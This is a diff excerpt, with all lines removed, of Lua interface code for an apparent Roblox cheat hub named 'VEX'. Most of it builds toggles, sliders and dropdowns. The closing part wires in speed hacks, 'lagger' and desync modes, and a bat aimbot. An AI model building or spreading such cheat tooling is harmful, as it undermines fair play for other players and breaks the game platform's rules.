-        Size = UDim2.new(0, 0, 1, 0),
-        AutomaticSize = Enum.AutomaticSize.X,
-        BackgroundTransparency = 1,
-    }, row)
-    create("UIListLayout", {
-        FillDirection = Enum.FillDirection.Horizontal,
-        HorizontalAlignment = Enum.HorizontalAlignment.Right,
-        VerticalAlignment = Enum.VerticalAlignment.Center,
-        Padding = UDim.new(0, 8),
-        SortOrder = Enum.SortOrder.LayoutOrder,
-    }, container)
-    -- keep the label clear of whatever controls this row holds (no text under sliders/switches)
-    local function fitLabel()
-        rowLabel.Size = UDim2.new(1, -(container.AbsoluteSize.X + 26), 1, 0)
-    end
-    container:GetPropertyChangedSignal("AbsoluteSize"):Connect(fitLabel)
-    task.defer(fitLabel)
-    return row, container
-end
-
-local function createKeybind(container, defaultKey, callback, bindKeyName)
-    local bind = { key = defaultKey, callback = callback, name = bindKeyName }
-    local box = create("TextButton", {
-        Size = UDim2.fromOffset(34, 26),
-        AutomaticSize = Enum.AutomaticSize.X,
-        LayoutOrder = 1,
-        BackgroundColor3 = THEME.field,
-        AutoButtonColor = false,
-        Text = defaultKey and defaultKey.Name or "-",
-        TextSize = 11,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.subText,
-    }, container)
-    addCorner(box, 8)
-    addPress(box)
-    local boxStroke = addStroke(box, THEME.stroke, 1, 0.5)
-    create("UIPadding", { PaddingLeft = UDim.new(0, 9), PaddingRight = UDim.new(0, 9) }, box)
-
-    box.MouseButton1Click:Connect(function()
-        Vex.playSfx("click")
-        if Vex.listening then return end
-        Vex.listening = true
-        _G._VexDuelsBeginKeyCapture()
-        box.Text = "..."
-        tween(boxStroke, { Color = THEME.accent, Transparency = 0 })
-        tween(box, { TextColor3 = THEME.accent })
-        local connection
-        connection = UserInputService.InputBegan:Connect(function(input)
-            if not _isBindableInput(input) then return end
-            connection:Disconnect()
-            local kc = input.KeyCode
-            if kc == Enum.KeyCode.Escape then
-                box.Text = bind.key and bind.key.Name or "-"
-            elseif kc == Enum.KeyCode.Backspace then
-                bind.key = nil
-                if bindKeyName then Keybinds[bindKeyName] = Enum.KeyCode.Unknown end
-                box.Text = "-"
-            else
-                local conflict = _kbConflict(kc, bindKeyName)
-                if conflict then
-                    notify("Conflict with " .. conflict)
-                    box.Text = bind.key and bind.key.Name or "-"
-                else
-                    bind.key = kc
-                    if bindKeyName then Keybinds[bindKeyName] = kc end
-                    box.Text = _keyName(kc)
-                end
-            end
-            tween(boxStroke, { Color = THEME.stroke, Transparency = 0.5 })
-            tween(box, { TextColor3 = THEME.subText })
-            _G._VexDuelsEndKeyCapture()
-            task.defer(function() Vex.listening = false end)
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end)
-    end)
-    bind.box = box
-    table.insert(Vex.binds, bind)
-    return bind
-end
-
-function Vex.refreshKeybinds()
-    for _, bind in ipairs(Vex.binds) do
-        if bind.name then
-            local kc = Keybinds[bind.name]
-            if typeof(kc) == "EnumItem" and kc ~= Enum.KeyCode.Unknown then
-                bind.key = kc
-                if bind.box then bind.box.Text = _keyName(kc) end
-            else
-                bind.key = nil
-                if bind.box then bind.box.Text = "-" end
-            end
-        end
-    end
-end
-_G._VynxRefreshKeybinds = Vex.refreshKeybinds
-
-local function createSwitch(container, default, onChanged)
-    local state = default
-    local track = create("TextButton", {
-        Size = UDim2.fromOffset(42, 22),
-        LayoutOrder = 2,
-        BackgroundColor3 = THEME.switchOff,
-        AutoButtonColor = false,
-        Text = "",
-    }, container)
-    addCorner(track, 11)
-    local glow = addStroke(track, THEME.accent, 1.5, 1)
-    local knob = create("Frame", {
-        Size = UDim2.fromOffset(16, 16),
-        AnchorPoint = Vector2.new(0, 0.5),
-        Position = UDim2.new(0, 3, 0.5, 0),
-        BackgroundColor3 = Color3.new(1, 1, 1),
-        BorderSizePixel = 0,
-    }, track)
-    addCorner(knob, 8)
-    local knobScale = create("UIScale", { Scale = 1 }, knob)
-
-    local function render(animate)
-        local trackGoal = { BackgroundColor3 = state and THEME.accent or THEME.switchOff }
-        local glowGoal = { Transparency = (state and Vex.clearMode) and 0.55 or 1 }
-        local knobGoal = {
-            BackgroundColor3 = state and Color3.fromRGB(14, 14, 14) or Color3.new(1, 1, 1),
-            Position = state and UDim2.new(1, -19, 0.5, 0) or UDim2.new(0, 3, 0.5, 0),
-        }
-        knob.Size = UDim2.fromOffset(16, 16)
-        if not animate then
-            track.BackgroundColor3 = trackGoal.BackgroundColor3
-            glow.Transparency = glowGoal.Transparency
-            knob.Position = knobGoal.Position
-            knob.BackgroundColor3 = knobGoal.BackgroundColor3
-            return
-        end
-        tween(track, trackGoal, MEDIUM)
-        tween(glow, glowGoal, MEDIUM)
-        tween(knob, knobGoal, POP)
-        knobScale.Scale = 1.2
-        tween(knobScale, { Scale = 1 }, POP)
-    end
-
-    local function flip(force)
-        if force ~= nil then
-            state = force and true or false
-        else
-            state = not state
-        end
-        render(true)
-        Vex.playSfx(state and "on" or "off")
-        onChanged(state)
-    end
-
-    local function silent(v)
-        state = v and true or false
-        render(true)
-    end
-
-    track.MouseButton1Click:Connect(function() flip() end)
-    table.insert(Vex.modeListeners, function()
-        tween(glow, { Transparency = (state and Vex.clearMode) and 0.55 or 1 }, MEDIUM)
-    end)
-    render(false)
-    return flip, function() return state end, silent
-end
-
-local function addToggle(page, text, key, default, bindKey, callback, bindKeyName)
-    local _, container = addRow(page, text)
-    Vex.config[key] = default
-    local flip, _getState, silentSet = createSwitch(container, default, function(state)
-        Vex.config[key] = state
-        notify(text .. (state and " enabled" or " disabled"))
-        if callback then callback(state) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end)
-    if bindKey or bindKeyName then
-        createKeybind(container, bindKey, flip, bindKeyName)
-    end
-    Vex.flips = Vex.flips or {}
-    Vex.silent = Vex.silent or {}
-    Vex.flips[key] = flip
-    Vex.silent[key] = function(v)
-        Vex.config[key] = v and true or false
-        silentSet(v)
-    end
-    return flip, container
-end
-
-local function addInput(page, text, key, default, callback)
-    local _, container = addRow(page, text)
-    Vex.config[key] = default
-    local box = create("TextBox", {
-        Size = UDim2.fromOffset(64, 28),
-        LayoutOrder = 2,
-        BackgroundColor3 = THEME.field,
-        Text = tostring(default),
-        TextSize = 13,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.text,
-        ClearTextOnFocus = false,
-    }, container)
-    addCorner(box, 8)
-    local boxStroke = addStroke(box, THEME.stroke, 1, 0.5)
-    box.Focused:Connect(function()
-        tween(boxStroke, { Color = THEME.accent, Transparency = 0 })
-    end)
-    box.FocusLost:Connect(function()
-        tween(boxStroke, { Color = THEME.stroke, Transparency = 0.5 })
-        local value = tonumber(box.Text)
-        if not value then
-            box.Text = tostring(Vex.config[key])
-            return
-        end
-        Vex.config[key] = value
-        box.Text = tostring(value)
-        if callback then callback(value) end
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end)
-    Vex.inputs = Vex.inputs or {}
-    Vex.inputs[key] = function(v)
-        Vex.config[key] = v
-        box.Text = tostring(v)
-    end
-    return box
-end
-
-local function addButton(page, text, buttonText, callback)
-    local _, container = addRow(page, text)
-    local button = create("TextButton", {
-        Size = UDim2.fromOffset(76, 28),
-        LayoutOrder = 2,
-        BackgroundColor3 = THEME.accent,
-        BackgroundTransparency = 0.75,
-        AutoButtonColor = false,
-        Text = buttonText,
-        TextSize = 11,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.text,
-    }, container)
-    addCorner(button, 8)
-    addStroke(button, THEME.accent, 1, 0.45)
-    addPress(button)
-    button.MouseEnter:Connect(function()
-        tween(button, { BackgroundTransparency = 0.5 })
-    end)
-    button.MouseLeave:Connect(function()
-        tween(button, { BackgroundTransparency = 0.75 })
-    end)
-    button.MouseButton1Click:Connect(callback)
-end
-
--- ─── dropdowns ───────────────────────────────────────────────────────────────
-Vex.openDropdown = nil
-function Vex.closeDropdown(instant)
-    local d = Vex.openDropdown
-    if not d then return end
-    Vex.openDropdown = nil
-    pcall(function()
-        d.catcher:Destroy()
-        if instant then
-            d.panel:Destroy()
-        else
-            tween(d.panel, { GroupTransparency = 1 })
-            tween(d.scale, { Scale = 0.94 })
-            task.delay(0.16, function() d.panel:Destroy() end)
-        end
-    end)
-end
-
--- options: list of strings. getV/setV: single -> getV() returns current, setV(v);
--- multi -> getV(option) returns bool, setV(option) toggles it.
--- Returns a refresh() function that re-reads the state into the button label.
-function Vex.addDropdownRow(page, text, options, getV, setV, opts)
-    opts = opts or {}
-    local multi = opts.multi == true
-    local row, container = addRow(page, text)
-    local btn = create("TextButton", {
-        Size = UDim2.fromOffset(opts.width or 108, 26),
-        LayoutOrder = 1,
-        BackgroundColor3 = THEME.accent,
-        BackgroundTransparency = 0.75,
-        AutoButtonColor = false,
-        Text = "",
-    }, container)
-    addCorner(btn, 8)
-    addStroke(btn, THEME.accent, 1, 0.45)
-    addPress(btn)
-    local lbl = create("TextLabel", {
-        Position = UDim2.fromOffset(8, 0),
-        Size = UDim2.new(1, -22, 1, 0),
-        BackgroundTransparency = 1,
-        Text = "",
-        TextSize = 11,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.text,
-        TextXAlignment = Enum.TextXAlignment.Left,
-        TextTruncate = Enum.TextTruncate.AtEnd,
-    }, btn)
-    local arrow = create("TextLabel", {
-        AnchorPoint = Vector2.new(1, 0.5),
-        Position = UDim2.new(1, -6, 0.5, 0),
-        Size = UDim2.fromOffset(10, 10),
-        BackgroundTransparency = 1,
-        Text = "▾",
-        TextSize = 11,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.subText,
-    }, btn)
-    btn.MouseEnter:Connect(function() tween(btn, { BackgroundTransparency = 0.5 }) end)
-    btn.MouseLeave:Connect(function() tween(btn, { BackgroundTransparency = 0.75 }) end)
-
-    local function isSel(o)
-        if multi then return getV(o) == true end
-        return tostring(getV()) == tostring(o)
-    end
-    local function summary()
-        if multi then
-            local n, first = 0, nil
-            for _, o in ipairs(options) do
-                if getV(o) then n = n + 1; first = first or o end
-            end
-            if n == 0 then return "None" end
-            if n == 1 then return tostring(first) end
-            return n .. " selected"
-        end
-        return tostring(getV())
-    end
-    local function refresh()
-        lbl.Text = summary()
-    end
-
-    local function openPanel()
-        if Vex.openDropdown and Vex.openDropdown.owner == btn then
-            Vex.closeDropdown()
-            return
-        end
-        Vex.closeDropdown(true)
-        local cam = workspace.CurrentCamera
-        local vp = cam and cam.ViewportSize or Vector2.new(1280, 720)
-        local itemH = 28
-        local w = math.max(btn.AbsoluteSize.X, opts.panelWidth or 150)
-        local h = math.min(#options * itemH + 10, 220)
-        local abs, size = btn.AbsolutePosition, btn.AbsoluteSize
-        local x = math.clamp(abs.X + size.X - w, 8, math.max(8, vp.X - w - 8))
-        local y = abs.Y + size.Y + 4
-        if y + h > vp.Y - 8 then y = abs.Y - h - 4 end
-        y = math.clamp(y, 8, math.max(8, vp.Y - h - 8))
-
-        local catcher = create("TextButton", {
-            Name = "VexDropCatcher",
-            Size = UDim2.fromScale(1, 1),
-            BackgroundTransparency = 1,
-            AutoButtonColor = false,
-            Text = "",
-            ZIndex = 800,
-        }, screenGui)
-        local panel = create("CanvasGroup", {
-            Name = "VexDropPanel",
-            Position = UDim2.fromOffset(x, y),
-            Size = UDim2.fromOffset(w, h),
-            BackgroundColor3 = Color3.fromRGB(16, 16, 16),
-            BackgroundTransparency = 0.04,
-            BorderSizePixel = 0,
-            GroupTransparency = 1,
-            ZIndex = 801,
-        }, screenGui)
-        addCorner(panel, 10)
-        addStroke(panel, THEME.stroke, 1, 0.35)
-        local pScale = create("UIScale", { Scale = 0.94 }, panel)
-        local list = create("ScrollingFrame", {
-            Size = UDim2.fromScale(1, 1),
-            BackgroundTransparency = 1,
-            BorderSizePixel = 0,
-            ScrollBarThickness = 3,
-            ScrollBarImageColor3 = THEME.stroke,
-            CanvasSize = UDim2.new(),
-            AutomaticCanvasSize = Enum.AutomaticSize.Y,
-            ZIndex = 802,
-        }, panel)
-        create("UIListLayout", { Padding = UDim.new(0, 2), SortOrder = Enum.SortOrder.LayoutOrder }, list)
-        create("UIPadding", {
-            PaddingTop = UDim.new(0, 5), PaddingBottom = UDim.new(0, 5),
-            PaddingLeft = UDim.new(0, 5), PaddingRight = UDim.new(0, 5),
-        }, list)
-
-        local paints = {}
-        local selectedIndex = 1
-        for i, o in ipairs(options) do
-            local item = create("TextButton", {
-                LayoutOrder = i,
-                Size = UDim2.new(1, 0, 0, itemH - 2),
-                BackgroundColor3 = THEME.accent,
-                BackgroundTransparency = 1,
-                AutoButtonColor = false,
-                Text = "",
-                ZIndex = 803,
-            }, list)
-            addCorner(item, 7)
-            local t = create("TextLabel", {
-                Position = UDim2.fromOffset(10, 0),
-                Size = UDim2.new(1, -30, 1, 0),
-                BackgroundTransparency = 1,
-                Text = tostring(o),
-                TextSize = 12,
-                Font = Enum.Font.GothamMedium,
-                TextColor3 = THEME.subText,
-                TextXAlignment = Enum.TextXAlignment.Left,
-                TextTruncate = Enum.TextTruncate.AtEnd,
-                ZIndex = 804,
-            }, item)
-            local dot = create("Frame", {
-                AnchorPoint = Vector2.new(1, 0.5),
-                Position = UDim2.new(1, -10, 0.5, 0),
-                Size = UDim2.fromOffset(7, 7),
-                BackgroundColor3 = THEME.accent,
-                BorderSizePixel = 0,
-                ZIndex = 804,
-            }, item)
-            addCorner(dot, 4)
-            local function paint()
-                local sel = isSel(o)
-                dot.Visible = sel
-                tween(t, { TextColor3 = sel and THEME.text or THEME.subText })
-                tween(item, { BackgroundTransparency = sel and 0.85 or 1 })
-            end
-            paints[i] = paint
-            if isSel(o) then selectedIndex = i end
-            paint()
-            item.MouseEnter:Connect(function()
-                if not isSel(o) then tween(item, { BackgroundTransparency = 0.92 }) end
-            end)
-            item.MouseLeave:Connect(function() paint() end)
-            item.MouseButton1Click:Connect(function()
-                Vex.playSfx(multi and "tick" or "click")
-                pcall(setV, o)
-                refresh()
-                if multi then
-                    for _, pnt in ipairs(paints) do pnt() end
-                else
-                    Vex.closeDropdown()
-                end
-            end)
-        end
-
-        Vex.openDropdown = { panel = panel, catcher = catcher, scale = pScale, owner = btn }
-        catcher.MouseButton1Click:Connect(function() Vex.closeDropdown() end)
-        tween(panel, { GroupTransparency = 0 }, MEDIUM)
-        tween(pScale, { Scale = 1 }, POP)
-        if not multi then
-            task.defer(function()
-                pcall(function()
-                    list.CanvasPosition = Vector2.new(0, math.max(0, (selectedIndex - 2) * itemH))
-                end)
-            end)
-        end
-    end
-
-    btn.MouseButton1Click:Connect(openPanel)
-    refresh()
-    return refresh, row, btn
-end
-
-local function addSlider(page, text, key, minimum, maximum, default, callback, releaseOnly)
-    local sliderRow, container = addRow(page, text)
-    Vex.config[key] = default
-    local valueLabel = create("TextLabel", {
-        Size = UDim2.fromOffset(32, 26),
-        LayoutOrder = 2,
-        BackgroundTransparency = 1,
-        Text = tostring(default),
-        TextSize = 12,
-        Font = Enum.Font.GothamBold,
-        TextColor3 = THEME.text,
-        TextXAlignment = Enum.TextXAlignment.Right,
-    }, container)
-    local hit = create("TextButton", {
-        Size = UDim2.fromOffset(76, 24),
-        LayoutOrder = 1,
-        BackgroundTransparency = 1,
-        AutoButtonColor = false,
-        Text = "",
-    }, container)
-    local rail = create("Frame", {
-        AnchorPoint = Vector2.new(0, 0.5),
-        Position = UDim2.fromScale(0, 0.5),
-        Size = UDim2.new(1, 0, 0, 5),
-        BackgroundColor3 = THEME.switchOff,
-        BorderSizePixel = 0,
-    }, hit)
-    addCorner(rail, 3)
-    local fill = create("Frame", {
-        Size = UDim2.fromScale((default - minimum) / (maximum - minimum), 1),
-        BackgroundColor3 = THEME.accent,
-        BorderSizePixel = 0,
-    }, rail)
-    addCorner(fill, 3)
-    local dot = create("Frame", {
-        Size = UDim2.fromOffset(13, 13),
-        AnchorPoint = Vector2.new(0.5, 0.5),
-        Position = UDim2.fromScale(1, 0.5),
-        BackgroundColor3 = Color3.new(1, 1, 1),
-        BorderSizePixel = 0,
-    }, fill)
-    addCorner(dot, 7)
-    addStroke(dot, Color3.new(0, 0, 0), 1, 0.7)
-    local sliding = false
-    local pendingValue = nil
-    local function setVisual(value)
-        value = math.clamp(value, minimum, maximum)
-        local alpha = (value - minimum) / (maximum - minimum)
-        Vex.config[key] = value
-        valueLabel.Text = tostring(value)
-        fill.Size = UDim2.fromScale(alpha, 1)
-    end
-    Vex.sliders = Vex.sliders or {}
-    Vex.sliders[key] = setVisual
-    local function update(positionX)
-        local alpha = math.clamp((positionX - rail.AbsolutePosition.X) / rail.AbsoluteSize.X, 0, 1)
-        local value = math.floor(minimum + (maximum - minimum) * alpha + 0.5)
-        Vex.config[key] = value
-        valueLabel.Text = tostring(value)
-        tween(fill, { Size = UDim2.fromScale(alpha, 1) }, TweenInfo.new(0.06))
-        if releaseOnly then
-            pendingValue = value          -- only preview the number; apply when the finger/mouse is released
-        elseif callback then
-            callback(value)
-        end
-    end
-    hit.InputBegan:Connect(function(input)
-        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-            sliding = true
-            Vex.playSfx("tick")
-            tween(dot, { Size = UDim2.fromOffset(18, 18) }, POP)
-            update(input.Position.X)
-        end
-    end)
-    track(UserInputService.InputChanged:Connect(function(input)
-        if sliding and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
-            update(input.Position.X)
-        end
-    end))
-    track(UserInputService.InputEnded:Connect(function(input)
-        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-            if sliding then tween(dot, { Size = UDim2.fromOffset(13, 13) }, POP) end
-            if sliding and releaseOnly and pendingValue ~= nil and callback then
-                local v = pendingValue
-                pendingValue = nil
-                callback(v)
-            end
-            sliding = false
-            if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-        end
-    end))
-    return sliderRow
-end
-
--- blur tracking
-local function updateBlurPart()
-    local currentCamera = workspace.CurrentCamera
-    if not currentCamera then return end
-    if blurPart.Parent ~= currentCamera then
-        blurPart.Parent = currentCamera
-    end
-    if not root.Visible then return end
-    local position = main.AbsolutePosition + Vector2.new(BLUR_INSET, BLUR_INSET)
-    local size = main.AbsoluteSize - Vector2.new(BLUR_INSET * 2, BLUR_INSET * 2)
-    if size.X <= 0 or size.Y <= 0 then return end
-    local cameraFrame = currentCamera.CFrame
-    local function toWorld(x, y)
-        local ray = currentCamera:ViewportPointToRay(x, y)
-        return ray.Origin + ray.Direction * (BLUR_DEPTH / ray.Direction:Dot(cameraFrame.LookVector))
-    end
-    local topLeft = toWorld(position.X, position.Y)
-    local bottomRight = toWorld(position.X + size.X, position.Y + size.Y)
-    local relative = cameraFrame:VectorToObjectSpace(bottomRight - topLeft)
-    blurPart.Size = Vector3.new(math.abs(relative.X), math.abs(relative.Y), 0.01)
-    blurPart.CFrame = CFrame.new((topLeft + bottomRight) / 2) * (cameraFrame - cameraFrame.Position)
-end
-track(RunService.RenderStepped:Connect(updateBlurPart))
-
-local function applyBlur(enabled)
-    Vex.blurActive = enabled
-    if enabled then dof.Enabled = true end
-    tween(blurPart, { Transparency = enabled and BLUR_TRANSPARENCY or 1 }, MEDIUM)
-    if not enabled then
-        task.delay(0.35, function()
-            if not Vex.blurActive then dof.Enabled = false end
-        end)
-    end
-end
-
-local function refreshBlur()
-    applyBlur(Vex.visible and Vex.clearMode and Vex.config.blurEnabled ~= false)
-end
-
-local setVisible
--- Pill: LOCKED to one spot (top-left, just under the Roblox menu buttons). It never
--- moves with the window and can't be dragged. Override with
--- _G._VexTagFixedPos = {x, y} (pixels) before running if you want it somewhere else.
-Vex.TAG_W, Vex.TAG_H = 72, 30
-local tag = create("TextButton", {
-    Name = "Tag",
-    Size = UDim2.fromOffset(Vex.TAG_W, Vex.TAG_H),
-    Position = UDim2.fromOffset(62, 51),
-    BackgroundColor3 = Color3.new(1, 1, 1),
-    BackgroundTransparency = 0.06,
-    AutoButtonColor = false,
-    Text = "",
-    Visible = false,
-    ZIndex = 500,
-}, screenGui)
-addCorner(tag, 15)
-create("UIGradient", {
-    Rotation = 90,
-    Color = ColorSequence.new(Color3.fromRGB(40, 40, 44), Color3.fromRGB(12, 12, 14)),
-}, tag)
-local tagStroke = addStroke(tag, Color3.new(1, 1, 1), 1.2, 0.35)
-local tagStrokeGrad = create("UIGradient", {
-    Color = ColorSequence.new({
-        ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 255, 255)),
-        ColorSequenceKeypoint.new(0.5, Color3.fromRGB(90, 90, 95)),
-        ColorSequenceKeypoint.new(1, Color3.fromRGB(255, 255, 255)),
-    }),
-}, tagStroke)
-TweenService:Create(tagStrokeGrad, TweenInfo.new(5, Enum.EasingStyle.Linear, Enum.EasingDirection.In, -1),
-    { Rotation = 360 }):Play()
--- soft drop shadow
-create("ImageLabel", {
-    Name = "Shadow",
-    AnchorPoint = Vector2.new(0.5, 0.5),
-    Position = UDim2.fromScale(0.5, 0.55),
-    Size = UDim2.new(1, 26, 1, 26),
-    BackgroundTransparency = 1,
-    Image = SHADOW_IMAGE,
-    ImageColor3 = Color3.new(0, 0, 0),
-    ImageTransparency = 0.55,
-    ScaleType = Enum.ScaleType.Slice,
-    SliceCenter = Rect.new(49, 49, 450, 450),
-    ZIndex = 499,
-}, tag)
--- pulsing status dot + wordmark
-local tagDot = create("Frame", {
-    AnchorPoint = Vector2.new(0, 0.5),
-    Position = UDim2.new(0, 12, 0.5, 0),
-    Size = UDim2.fromOffset(7, 7),
-    BackgroundColor3 = Color3.new(1, 1, 1),
-    BorderSizePixel = 0,
-    ZIndex = 501,
-}, tag)
-addCorner(tagDot, 4)
-TweenService:Create(tagDot, TweenInfo.new(1.1, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut, -1, true),
-    { BackgroundTransparency = 0.65 }):Play()
-create("TextLabel", {
-    Position = UDim2.fromOffset(26, 0),
-    Size = UDim2.new(1, -30, 1, 0),
-    BackgroundTransparency = 1,
-    Text = "VEX",
-    TextSize = 13,
-    Font = Enum.Font.GothamBlack,
-    TextColor3 = THEME.text,
-    TextXAlignment = Enum.TextXAlignment.Left,
-    ZIndex = 501,
-}, tag)
-local tagScale = create("UIScale", { Scale = 0.6 }, tag)
-tag.MouseEnter:Connect(function()
-    tween(tag, { BackgroundTransparency = 0 })
-    tween(tagStroke, { Transparency = 0.1 })
-end)
-tag.MouseLeave:Connect(function()
-    tween(tag, { BackgroundTransparency = 0.06 })
-    tween(tagStroke, { Transparency = 0.35 })
-    if Vex.tagGen and not Vex.visible then tween(tagScale, { Scale = 1 }, POP) end
-end)
-tag.MouseButton1Down:Connect(function()
-    tween(tagScale, { Scale = 0.9 }, FAST)
-end)
-tag.MouseButton1Up:Connect(function()
-    if not Vex.visible then tween(tagScale, { Scale = 1 }, POP) end
-end)
-function Vex.placeTag()
-    local fixed = _G._VexTagFixedPos
-    local x, y = 62, 51
-    if type(fixed) == "table" and tonumber(fixed[1]) and tonumber(fixed[2]) then
-        x, y = fixed[1], fixed[2]
-    end
-    tag.Position = UDim2.fromOffset(x, y)
-end
-Vex.placeTag()
-tag.MouseButton1Click:Connect(function()
-    setVisible(true)
-end)
-
-function setVisible(visible)
-    if Vex.visible ~= visible then Vex.playSfx(visible and "open" or "close") end
-    Vex.visible = visible
-    Vex.closeDropdown(true)
-    Vex.tagGen = (Vex.tagGen or 0) + 1
-    local myGen = Vex.tagGen
-    if visible then
-        tween(tagScale, { Scale = 0.6 })
-        task.delay(0.15, function()
-            if Vex.visible and Vex.tagGen == myGen then tag.Visible = false end
-        end)
-        root.Visible = true
-        tween(rootScale, { Scale = uiBaseScale() }, POP)
-        tween(canvas, { GroupTransparency = 0 }, MEDIUM)
-        tween(main, { BackgroundTransparency = Vex.clearMode and GLASS_TRANSPARENCY or SOLID.transparency }, MEDIUM)
-        refreshBlur()
-        return
-    end
-    if not Vex.unloaded then
-        Vex.placeTag()
-        tag.Visible = true
-        tag.BackgroundTransparency = 0.06
-        tween(tagScale, { Scale = 1 }, POP)
-    end
-    tween(rootScale, { Scale = uiBaseScale() * 0.92 })
-    tween(canvas, { GroupTransparency = 1 })
-    tween(main, { BackgroundTransparency = 1 })
-    applyBlur(false)
-    task.delay(0.17, function()
-        if not Vex.visible and Vex.tagGen == myGen then root.Visible = false end
-    end)
-end
-_G._VexDuelsSetHubVisible = setVisible
-_G._VexDuelsHubShown = function() return Vex.visible end
-
-function Vex.unload()
-    Vex.unloaded = true
-    for _, connection in ipairs(Vex.connections) do
-        pcall(function() connection:Disconnect() end)
-    end
-    setVisible(false)
-    task.delay(0.3, function()
-        screenGui:Destroy()
-        blurPart:Destroy()
-        dof:Destroy()
-    end)
-end
-
-local function applyClearMode(enabled)
-    Vex.clearMode = enabled
-    for _, gloss in ipairs(Vex.glassFrames) do
-        gloss.Visible = enabled
-    end
-    for _, shade in ipairs(Vex.shades) do
-        shade.Enabled = enabled
-    end
-    rimGradient.Enabled = enabled
-    rimStroke.Color = enabled and Color3.new(1, 1, 1) or THEME.stroke
-    rimStroke.Transparency = enabled and 0.1 or 0.4
-    main.BackgroundColor3 = enabled and Color3.new(1, 1, 1) or SOLID.background
-    if Vex.visible then
-        tween(main, { BackgroundTransparency = enabled and GLASS_TRANSPARENCY or SOLID.transparency }, MEDIUM)
-    end
-    for _, entry in ipairs(Vex.rows) do
-        tween(entry.row, {
-            BackgroundColor3 = enabled and THEME.row or SOLID.row,
-            BackgroundTransparency = enabled and 0.3 or SOLID.rowTransparency,
-        }, MEDIUM)
-    end
-    for _, listener in ipairs(Vex.modeListeners) do
-        listener()
-    end
-    refreshBlur()
-end
-
--- ═══════════════════════════════════════════════════════════════════════════════
--- TABS + FEATURES (wired to original logic)
--- ═══════════════════════════════════════════════════════════════════════════════
-
-local speedPage   = createTab("SPEED", 1)
-local combatPage  = createTab("COMBAT", 2)
-local stealPage   = createTab("STEAL", 3)
-local visualPage  = createTab("VISUAL", 4)
-local systemPage  = createTab("SYSTEM", 5)
-
--- SPEED
-addSection(speedPage, "Speed Configuration")
-addInput(speedPage, "Normal Speed", "normalSpeed", _G.NormalSpeed_Normal, function(v)
-    _G.NormalSpeed_Normal = math.clamp(v, 0.1, 9999)
-    Spd.Refresh()
-end)
-addInput(speedPage, "Carry Speed", "carrySpeed", _G.NormalSpeed_Carry, function(v)
-    _G.NormalSpeed_Carry = math.clamp(v, 0.1, 9999)
-    Spd.Refresh()
-end)
-addToggle(speedPage, "Carry Mode", "carryMode", false, nil, function(on)
-    if on then Spd.Button("normal", true) else Spd.SetProfile("normal", false) end
-end)
-
-addToggle(speedPage, "Auto Speed", "autoSpeed", _G._VynxAutoSpeedOn == true, nil, function(on)
-    _G._VynxAutoSpeedOn = on
-    if VisualSetters.AutoSpeed then pcall(VisualSetters.AutoSpeed, on) end
-end)
-
-addSection(speedPage, "Lagger / Custom")
-addInput(speedPage, "Lagger Normal", "laggerNormal", _G.LaggerSpeed_Normal, function(v)
-    _G.LaggerSpeed_Normal = math.clamp(v, 0.1, 9999)
-    Spd.Refresh()
-end)
-addInput(speedPage, "Lagger Carry", "laggerCarry", _G.LaggerSpeed_Carry, function(v)
-    _G.LaggerSpeed_Carry = math.clamp(v, 0.1, 9999)
-    Spd.Refresh()
-end)
-addToggle(speedPage, "Lagger Mode", "laggerMode", false, nil, function(on)
-    if on then Spd.Button("lagger", false) else Spd.SetProfile("normal", false) end
-end)
-addInput(speedPage, "Custom Normal", "desyncNormal", _G.DesyncSpeed_Normal, function(v)
-    _G.DesyncSpeed_Normal = math.clamp(v, 0.1, 9999)
-    Spd.Refresh()
-end)
-addInput(speedPage, "Custom Carry", "desyncCarry", _G.DesyncSpeed_Carry, function(v)
-    _G.DesyncSpeed_Carry = math.clamp(v, 0.1, 9999)
-    Spd.Refresh()
-end)
-addToggle(speedPage, "Custom Speed", "customMode", false, nil, function(on)
-    if on then Spd.Button("custom", false) else Spd.SetProfile("normal", false) end
-end)
-
-addSection(speedPage, "Speed Options")
-_G._VynxRefreshSpeedMethod = Vex.addDropdownRow(speedPage, "Speed Change Method", {"V1", "V2"},
-    function() return (_G._VynxSpeedMethod == "V2") and "V2" or "V1" end,
-    function(v)
-        _G._VynxSpeedMethod = v
-        Spd.Refresh()
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end, { width = 84, panelWidth = 110 })
-if _G._VynxAutoSpeedMode == "On Carry" then _G._VynxAutoSpeedMode = "On Pick Up" end
-_G._VynxAutoSpeedMode = _G._VynxAutoSpeedMode or "On Pick Up"
-_G._VynxAutoSpeedOn = _G._VynxAutoSpeedOn or false
-addToggle(speedPage, "Auto Speed", "autoSpeed", _G._VynxAutoSpeedOn, nil, function(on)
-    _G._VynxAutoSpeedOn = on
-end)
-_G._VynxRefreshAutoSpeedMode = Vex.addDropdownRow(speedPage, "Auto Speed Mode", {"On Pick Up", "Soft Steal"},
-    function() return _G._VynxAutoSpeedMode or "On Pick Up" end,
-    function(v)
-        _G._VynxAutoSpeedMode = v
-        if _G.KRIXSaveNow then pcall(_G.KRIXSaveNow) end
-    end)
-
--- COMBAT
-addSection(combatPage, "Aimbot")
-Vex.flips = Vex.flips or {}
-Vex.flips.autoBat = addToggle(combatPage, "Bat Aimbot", "autoBat", false, nil, function(on)
-    _G._VezyBatAimbotOn = on
-    autoBatToggled = on
-    if on then
-        if _G.VezyStartBatAimbotDispatch then pcall(_G.VezyStartBatAimbotDispatch)
-        elseif _G.VezyStartBatAimbot then pcall(_G.VezyStartBatAimbot) end
-    else
-        if _G.VezyStopBatAimbot then pcall(_G.VezyStopBatAimbot) end
-    end
